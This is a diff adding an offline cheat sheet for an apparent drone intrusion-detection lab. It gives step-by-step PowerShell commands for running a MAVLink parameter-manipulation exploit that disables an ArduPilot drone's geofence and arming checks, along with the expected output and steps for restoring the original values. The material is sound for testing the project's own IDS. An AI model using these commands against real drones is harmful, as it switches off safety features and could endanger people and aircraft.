@@ -1,0 +1,110 @@
+===========================================================================
+ OFFLINE CHEAT SHEET - run the parameter script against the drone & check it
+ PC = 10.0.0.1   drone = 10.0.0.2
+===========================================================================
+
+Run everything from this folder in PowerShell:
+
+    cd C:\Users\princ\Downloads\SPIDERS_OFFLINE\SPIDERS.Mk1-main
+
+PY  = .venv\Scripts\python.exe
+ATK = "C:\Users\princ\Downloads\Drone-hijack-main\Drone-hijack-main\exploits\injection\parameter_manipulation.py"
+CHK = firmware\attack_lab\check_link.py
+
+---------------------------------------------------------------------------
+STEP 0. Start MAVLink on the drone (your SSH script)
+---------------------------------------------------------------------------
+Run your SSH script so ArduPilot is up and sending MAVLink. Remember HOW it
+sends - that decides the connection string in step 1:
+
+  * If the drone SENDS to the PC on a UDP port (e.g. "udp:10.0.0.1:6000"),
+    the PC LISTENS:            udpin:0.0.0.0:6000
+  * If the drone runs a TCP server (ArduPilot default is port 5760),
+    the PC CONNECTS:           tcp:10.0.0.2:5760
+  * If the drone expects the PC to send first on a UDP port,
+    the PC sends out:          udp:10.0.0.2:14550
+
+---------------------------------------------------------------------------
+STEP 1. Find the working connection string (do this FIRST, every time)
+---------------------------------------------------------------------------
+Try these one by one until one says "TWO-WAY comms OK". Stop at the first
+that works - that is YOUR connection string.
+
+    .venv\Scripts\python.exe firmware\attack_lab\check_link.py udpin:0.0.0.0:6000
+    .venv\Scripts\python.exe firmware\attack_lab\check_link.py udpin:0.0.0.0:14550
+    .venv\Scripts\python.exe firmware\attack_lab\check_link.py tcp:10.0.0.2:5760
+    .venv\Scripts\python.exe firmware\attack_lab\check_link.py udp:10.0.0.2:14550
+
+What the output means:
+  "[-] NO heartbeat in 10 s"  -> wrong string, nothing arriving. Try the next.
+  "[+] heartbeat received ... [+] TWO-WAY comms OK"
+                              -> THIS is your connection string. Use it below.
+  "[+] heartbeat ... [-] no PARAM_VALUE reply"
+                              -> telemetry comes in but your writes don't reach
+                                 the drone; try a different string (tcp:, or udp:).
+
+Note: only ONE program can hold a UDP port. Close Mission Planner / QGC / the
+SPIDERS GCS before testing, or they will take the stream.
+
+Call your working string CONN below (e.g. CONN = udpin:0.0.0.0:6000).
+
+---------------------------------------------------------------------------
+STEP 2. (optional) Note the current value before you change it
+---------------------------------------------------------------------------
+check_link.py already prints FENCE_ENABLE's current value. Write it down so
+you can confirm the change and put it back afterwards.
+
+---------------------------------------------------------------------------
+STEP 3. Run the parameter manipulation script
+---------------------------------------------------------------------------
+Replace CONN with your working string from step 1.
+
+  Disable geofence:
+    .venv\Scripts\python.exe "C:\Users\princ\Downloads\Drone-hijack-main\Drone-hijack-main\exploits\injection\parameter_manipulation.py" CONN disable-geofence
+
+  Disable arming checks:
+    .venv\Scripts\python.exe "...\parameter_manipulation.py" CONN disable-arming
+
+  Set one parameter by name:
+    .venv\Scripts\python.exe "...\parameter_manipulation.py" CONN set FENCE_ENABLE 0
+
+SUCCESS looks like:
+    [*] Setting parameter: FENCE_ENABLE = 0 (type: 6)
+    [+] Parameter set successfully: FENCE_ENABLE = 0.0
+
+FAILURE looks like:
+    [-] Failed to set parameter or no acknowledgment received
+  -> go back to step 1; your CONN is wrong or no telemetry is flowing.
+
+---------------------------------------------------------------------------
+STEP 4. Where to see the effect
+---------------------------------------------------------------------------
+a) The script's own "[+] Parameter set successfully" line.
+
+b) The parameter value on the drone - read it back:
+       .venv\Scripts\python.exe firmware\attack_lab\check_link.py CONN
+   (it prints FENCE_ENABLE; it should now show the new value.)
+
+c) YOUR IDS catching the attack (the point of the project):
+   - On the drone console (the SSH window running ArduPilot) watch for:
+         [PIDS] PAR THREAT LV...   <- native AP_IDS flagged the write
+         PUSHPAK IDS: ...PARAMETER...   <- the Lua script flagged it
+   - In the SPIDERS GCS (if connected to watch), the IDS page shows a
+     PARAMETER alert.
+
+---------------------------------------------------------------------------
+STEP 5. Put it back (so the drone is safe afterwards)
+---------------------------------------------------------------------------
+    .venv\Scripts\python.exe "...\parameter_manipulation.py" CONN set FENCE_ENABLE 1
+Restore any value you changed to what you wrote down in step 2.
+
+---------------------------------------------------------------------------
+SAFETY
+---------------------------------------------------------------------------
+disable-geofence / disable-arming / disable-failsafe turn OFF real safety
+features. Keep the PROPELLERS OFF the whole time.
+
+TROUBLE: everything times out / no heartbeat on every string
+  -> you are not on the drone's network. Check:  ping 10.0.0.2
+     If that times out, your PC is not on the 10.0.0.x Wi-Fi.
+===========================================================================
